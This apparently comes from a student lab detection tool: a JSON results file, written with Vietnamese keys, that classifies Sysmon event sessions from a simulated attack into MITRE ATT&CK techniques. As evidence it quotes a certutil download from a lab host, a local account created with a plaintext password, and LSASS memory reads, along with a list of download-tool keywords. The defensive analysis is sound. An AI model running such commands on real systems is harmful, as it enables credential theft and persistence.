@@ -1,0 +1,415 @@
+{
+ "phien_ban_dinh_dang": 1,
+ "tao_luc": "2026-12-07 15:46:47",
+ "cau_hinh": {
+  "che_do": "khong_slm",
+  "model": null,
+  "nguong": 0.5,
+  "so_ung_vien": 3,
+  "so_luot": null,
+  "canh_bao": false,
+  "mo_hinh": "models/mau_chuoi.json",
+  "luat_startup": false,
+  "chi_xet_phien": null,
+  "mo_hinh_sha256": "4255be121581",
+  "git_commit": "528acd4"
+ },
+ "log": [
+  "../../log-chuoi/tuan7-t1-chuoi-tan-cong.evtx"
+ ],
+ "tong_su_kien": 62,
+ "so_phien_gom": 7,
+ "tong_ket": {
+  "so_phien_da_xet": 7,
+  "BINH_THUONG": 6,
+  "CHUA_XAC_NHAN": 0,
+  "KET_LUAN": 1,
+  "LOI_SLM": 0
+ },
+ "phien": [
+  {
+   "so": 1,
+   "may": "DACN-LAB",
+   "nguoi_dung": "DACN-LAB\\lab",
+   "logon_id": "0x91427",
+   "so_su_kien": 29,
+   "so_cay_tien_trinh": 1,
+   "bat_dau": "2026-11-24 17:08:04.271000",
+   "ket_thuc": "2026-11-24 17:12:43.741000",
+   "do_dai_chuoi": 27,
+   "chuoi_ky_hieu": [
+    "TAO_TIEN_TRINH:wevtutil.exe",
+    "KET_NOI_MANG:8000",
+    "TAO_TIEN_TRINH:certutil.exe",
+    "KET_NOI_MANG:8000",
+    "TAO_TIEN_TRINH:hostname.exe",
+    "TAO_TIEN_TRINH:whoami.exe",
+    "TAO_TIEN_TRINH:cmd.exe",
+    "TAO_TIEN_TRINH:powershell.exe",
+    "TAO_FILE:*.ps1",
+    "TAO_TIEN_TRINH:hostname.exe",
+    "TAO_TIEN_TRINH:whoami.exe",
+    "TAO_TIEN_TRINH:cmd.exe",
+    "TAO_TIEN_TRINH:reg.exe",
+    "SUA_REGISTRY:Run",
+    "TAO_TIEN_TRINH:net.exe",
+    "TAO_TIEN_TRINH:net1.exe",
+    "TAO_TIEN_TRINH:hostname.exe",
+    "TAO_TIEN_TRINH:whoami.exe",
+    "TAO_TIEN_TRINH:hostname.exe",
+    "TAO_TIEN_TRINH:whoami.exe",
+    "TAO_TIEN_TRINH:powershell.exe",
+    "TAO_FILE:*.ps1",
+    "TAO_TIEN_TRINH:rundll32.exe",
+    "MO_BO_NHO:lsass.exe:DOC_BO_NHO",
+    "TAO_FILE:*.dmp",
+    "MO_BO_NHO:lsass.exe:DAY_DU",
+    "TAO_TIEN_TRINH:wevtutil.exe"
+   ],
+   "ung_vien": [
+    {
+     "ma": "T1136.001",
+     "ten": "Create Account: Local Account",
+     "diem": 0.9888,
+     "dat_nguong": true
+    },
+    {
+     "ma": "T1003.001",
+     "ten": "OS Credential Dumping: LSASS Memory (đánh cắp thông tin đăng nhập từ bộ nhớ LSASS)",
+     "diem": 0.9778,
+     "dat_nguong": true
+    },
+    {
+     "ma": "T1105",
+     "ten": "Ingress Tool Transfer",
+     "diem": 0.9742,
+     "dat_nguong": true
+    }
+   ],
+   "diem_cao_nhat": 0.9888,
+   "luat_startup": null,
+   "doan_khop_nhat": [
+    "TAO_TIEN_TRINH:whoami.exe",
+    "TAO_TIEN_TRINH:cmd.exe",
+    "TAO_TIEN_TRINH:reg.exe",
+    "SUA_REGISTRY:Run",
+    "TAO_TIEN_TRINH:net.exe",
+    "TAO_TIEN_TRINH:net1.exe"
+   ],
+   "dau_vet": {
+    "T1136.001": {
+     "du": true,
+     "thieu": [],
+     "bang_chung": [
+      {
+       "ten": "Tạo tài khoản cục bộ: net user ... /add, New-LocalUser",
+       "dong": [
+        "17:10:20.611 [1] net.exe: \"C:\\WINDOWS\\system32\\net.exe\" user dacntest MatKhauThu123! /add",
+        "17:10:20.635 [1] net1.exe: C:\\WINDOWS\\system32\\net1 user dacntest MatKhauThu123! /add"
+       ]
+      }
+     ]
+    },
+    "T1003.001": {
+     "du": true,
+     "thieu": [],
+     "bang_chung": [
+      {
+       "ten": "Đọc bộ nhớ lsass.exe (Event 10 có quyền PROCESS_VM_READ, trừ tiến trình hệ thống lúc khởi động)",
+       "dong": [
+        "17:11:16.688 [10] rundll32.exe: C:\\WINDOWS\\system32\\lsass.exe (quyền 0x1410)",
+        "17:11:16.698 [10] rundll32.exe: C:\\WINDOWS\\system32\\lsass.exe (quyền 0x1fffff)"
+       ]
+      }
+     ]
+    },
+    "T1105": {
+     "du": true,
+     "thieu": [],
+     "bang_chung": [
+      {
+       "ten": "Tải tệp từ xa: certutil -urlcache, bitsadmin /transfer, curl, wget, Invoke-WebRequest, DownloadFile...",
+       "dong": [
+        "17:08:56.336 [1] certutil.exe: \"C:\\WINDOWS\\system32\\certutil.exe\" -urlcache -split -f http://192.168.159.1:8000/a.txt a.txt"
+       ]
+      }
+     ]
+    }
+   },
+   "buoc_4": {
+    "cach": "khong_slm",
+    "nguon": "KHÔNG SLM, chỉ luật + dấu vết",
+    "giay": 0.0,
+    "so_dong_gui": null,
+    "tra_ve": {
+     "ma_ky_thuat": "T1136.001",
+     "bang_chung": [
+      "17:10:20.611 [1] net.exe: \"C:\\WINDOWS\\system32\\net.exe\" user dacntest MatKhauThu123! /add",
+      "17:10:20.635 [1] net1.exe: C:\\WINDOWS\\system32\\net1 user dacntest MatKhauThu123! /add"
+     ],
+     "ly_do": "Không SLM: chọn ứng viên điểm cao nhất có đủ dấu vết bắt buộc."
+    }
+   },
+   "dieu_tra": null,
+   "kiem_chung": {
+    "ma": "T1136.001",
+    "trong_ung_vien": true,
+    "du_dau_vet": true,
+    "bang_chung_that": "2/2",
+    "bang_chung_slm": [
+     "17:10:20.611 [1] net.exe: \"C:\\WINDOWS\\system32\\net.exe\" user dacntest MatKhauThu123! /add",
+     "17:10:20.635 [1] net1.exe: C:\\WINDOWS\\system32\\net1 user dacntest MatKhauThu123! /add"
+    ]
+   },
+   "canh_bao": null,
+   "buoc_dung": 5,
+   "ket_qua": "KET_LUAN",
+   "ma": "T1136.001",
+   "diem": 0.9888,
+   "ly_do": "T1136.001 nằm trong ứng viên và đủ dấu vết bắt buộc (bước 5 kiểm chứng đạt).",
+   "bang_chung": [
+    "17:10:20.611 [1] net.exe: \"C:\\WINDOWS\\system32\\net.exe\" user dacntest MatKhauThu123! /add",
+    "17:10:20.635 [1] net1.exe: C:\\WINDOWS\\system32\\net1 user dacntest MatKhauThu123! /add"
+   ]
+  },
+  {
+   "so": 2,
+   "may": "DACN-LAB",
+   "nguoi_dung": "NT AUTHORITY\\SYSTEM",
+   "logon_id": "0x3e7",
+   "so_su_kien": 8,
+   "so_cay_tien_trinh": 2,
+   "bat_dau": "2026-11-24 17:08:25.445000",
+   "ket_thuc": "2026-11-24 17:11:48.697000",
+   "do_dai_chuoi": 6,
+   "chuoi_ky_hieu": [
+    "TAO_TIEN_TRINH:wmiadap.exe",
+    "SUA_REGISTRY:khac",
+    "TAO_TIEN_TRINH:taskhostw.exe",
+    "TAO_TIEN_TRINH:microsoftedgeupdate.exe",
+    "TAO_TIEN_TRINH:taskhostw.exe",
+    "MO_BO_NHO:lsass.exe:TRUY_VAN"
+   ],
+   "ung_vien": [
+    {
+     "ma": "T1021.001",
+     "ten": "Remote Services: Remote Desktop Protocol",
+     "diem": 0.0149
+    },
+    {
+     "ma": "T1003.001",
+     "ten": "OS Credential Dumping: LSASS Memory (đánh cắp thông tin đăng nhập từ bộ nhớ LSASS)",
+     "diem": 0.0109
+    },
+    {
+     "ma": "T1059.001",
+     "ten": "Command and Scripting Interpreter: PowerShell",
+     "diem": 0.0015
+    }
+   ],
+   "diem_cao_nhat": 0.0149,
+   "luat_startup": null,
+   "doan_khop_nhat": null,
+   "dau_vet": null,
+   "buoc_4": null,
+   "dieu_tra": null,
+   "kiem_chung": null,
+   "canh_bao": null,
+   "buoc_dung": 2,
+   "ket_qua": "BINH_THUONG",
+   "ma": null,
+   "diem": 0.0149,
+   "ly_do": "Điểm khớp cao nhất 0.015 dưới ngưỡng, dừng ở bước 2.",
+   "bang_chung": []
+  },
+  {
+   "so": 3,
+   "may": "DACN-LAB",
+   "nguoi_dung": null,
+   "logon_id": "(không rõ LogonId, cây {af572623-c39d-6b05-6400-000000000d00})",
+   "so_su_kien": 14,
+   "so_cay_tien_trinh": 1,
+   "bat_dau": "2026-11-24 17:08:52.761000",
+   "ket_thuc": "2026-11-24 17:12:52.897000",
+   "do_dai_chuoi": 1,
+   "chuoi_ky_hieu": [
+    "MO_BO_NHO:lsass.exe:TRUY_VAN"
+   ],
+   "ung_vien": [
+    {
+     "ma": "T1003.001",
+     "ten": "OS Credential Dumping: LSASS Memory (đánh cắp thông tin đăng nhập từ bộ nhớ LSASS)",
+     "diem": 0.0036
+    }
+   ],
+   "diem_cao_nhat": 0.0036,
+   "luat_startup": null,
+   "doan_khop_nhat": null,
+   "dau_vet": null,
+   "buoc_4": null,
+   "dieu_tra": null,
+   "kiem_chung": null,
+   "canh_bao": null,
+   "buoc_dung": 2,
+   "ket_qua": "BINH_THUONG",
+   "ma": null,
+   "diem": 0.0036,
+   "ly_do": "Điểm khớp cao nhất 0.004 dưới ngưỡng, dừng ở bước 2.",
+   "bang_chung": []
+  },
+  {
+   "so": 4,
+   "may": "DACN-LAB",
+   "nguoi_dung": null,
+   "logon_id": "(không rõ LogonId, cây {af572623-c392-6b05-1100-000000000d00})",
+   "so_su_kien": 8,
+   "so_cay_tien_trinh": 1,
+   "bat_dau": "2026-11-24 17:08:54.933000",
+   "ket_thuc": "2026-11-24 17:11:52.626000",
+   "do_dai_chuoi": 1,
+   "chuoi_ky_hieu": [
+    "MO_BO_NHO:lsass.exe:TRUY_VAN"
+   ],
+   "ung_vien": [
+    {
+     "ma": "T1003.001",
+     "ten": "OS Credential Dumping: LSASS Memory (đánh cắp thông tin đăng nhập từ bộ nhớ LSASS)",
+     "diem": 0.0036
+    }
+   ],
+   "diem_cao_nhat": 0.0036,
+   "luat_startup": null,
+   "doan_khop_nhat": null,
+   "dau_vet": null,
+   "buoc_4": null,
+   "dieu_tra": null,
+   "kiem_chung": null,
+   "canh_bao": null,
+   "buoc_dung": 2,
+   "ket_qua": "BINH_THUONG",
+   "ma": null,
+   "diem": 0.0036,
+   "ly_do": "Điểm khớp cao nhất 0.004 dưới ngưỡng, dừng ở bước 2.",
+   "bang_chung": []
+  },
+  {
+   "so": 5,
+   "may": "DACN-LAB",
+   "nguoi_dung": "DACN-LAB\\lab",
+   "logon_id": "0x914b8",
+   "so_su_kien": 1,
+   "so_cay_tien_trinh": 1,
+   "bat_dau": "2026-11-24 17:10:18.661000",
+   "ket_thuc": "2026-11-24 17:10:18.661000",
+   "do_dai_chuoi": 1,
+   "chuoi_ky_hieu": [
+    "TAO_TIEN_TRINH:taskhostw.exe"
+   ],
+   "ung_vien": [],
+   "diem_cao_nhat": 0.0,
+   "luat_startup": null,
+   "doan_khop_nhat": null,
+   "dau_vet": null,
+   "buoc_4": null,
+   "dieu_tra": null,
+   "kiem_chung": null,
+   "canh_bao": null,
+   "buoc_dung": 2,
+   "ket_qua": "BINH_THUONG",
+   "ma": null,
+   "diem": 0.0,
+   "ly_do": "Không đoạn nào khớp mẫu đã train.",
+   "bang_chung": []
+  },
+  {
+   "so": 6,
+   "may": "DACN-LAB",
+   "nguoi_dung": "DACN-LAB\\lab",
+   "logon_id": "(không rõ LogonId, cây {af572623-c3ce-6b05-8b00-000000000d00})",
+   "so_su_kien": 1,
+   "so_cay_tien_trinh": 1,
+   "bat_dau": "2026-11-24 17:10:25.181000",
+   "ket_thuc": "2026-11-24 17:10:25.181000",
+   "do_dai_chuoi": 1,
+   "chuoi_ky_hieu": [
+    "SUA_REGISTRY:khac"
+   ],
+   "ung_vien": [
+    {
+     "ma": "T1021.001",
+     "ten": "Remote Services: Remote Desktop Protocol",
+     "diem": 0.0149
+    },
+    {
+     "ma": "T1003.001",
+     "ten": "OS Credential Dumping: LSASS Memory (đánh cắp thông tin đăng nhập từ bộ nhớ LSASS)",
+     "diem": 0.0109
+    },
+    {
+     "ma": "T1059.001",
+     "ten": "Command and Scripting Interpreter: PowerShell",
+     "diem": 0.0015
+    }
+   ],
+   "diem_cao_nhat": 0.0149,
+   "luat_startup": null,
+   "doan_khop_nhat": null,
+   "dau_vet": null,
+   "buoc_4": null,
+   "dieu_tra": null,
+   "kiem_chung": null,
+   "canh_bao": null,
+   "buoc_dung": 2,
+   "ket_qua": "BINH_THUONG",
+   "ma": null,
+   "diem": 0.0149,
+   "ly_do": "Điểm khớp cao nhất 0.015 dưới ngưỡng, dừng ở bước 2.",
+   "bang_chung": []
+  },
+  {
+   "so": 7,
+   "may": "DACN-LAB",
+   "nguoi_dung": "DACN-LAB\\lab",
+   "logon_id": "(không rõ LogonId, cây {af572623-c41d-6b05-d300-000000000d00})",
+   "so_su_kien": 1,
+   "so_cay_tien_trinh": 1,
+   "bat_dau": "2026-11-24 17:11:38.020000",
+   "ket_thuc": "2026-11-24 17:11:38.020000",
+   "do_dai_chuoi": 1,
+   "chuoi_ky_hieu": [
+    "SUA_REGISTRY:khac"
+   ],
+   "ung_vien": [
+    {
+     "ma": "T1021.001",
+     "ten": "Remote Services: Remote Desktop Protocol",
+     "diem": 0.0149
+    },
+    {
+     "ma": "T1003.001",
+     "ten": "OS Credential Dumping: LSASS Memory (đánh cắp thông tin đăng nhập từ bộ nhớ LSASS)",
+     "diem": 0.0109
+    },
+    {
+     "ma": "T1059.001",
+     "ten": "Command and Scripting Interpreter: PowerShell",
+     "diem": 0.0015
+    }
+   ],
+   "diem_cao_nhat": 0.0149,
+   "luat_startup": null,
+   "doan_khop_nhat": null,
+   "dau_vet": null,
+   "buoc_4": null,
+   "dieu_tra": null,
+   "kiem_chung": null,
+   "canh_bao": null,
+   "buoc_dung": 2,
+   "ket_qua": "BINH_THUONG",
+   "ma": null,
+   "diem": 0.0149,
+   "ly_do": "Điểm khớp cao nhất 0.015 dưới ngưỡng, dừng ở bước 2.",
+   "bang_chung": []
+  }
+ ]
+}
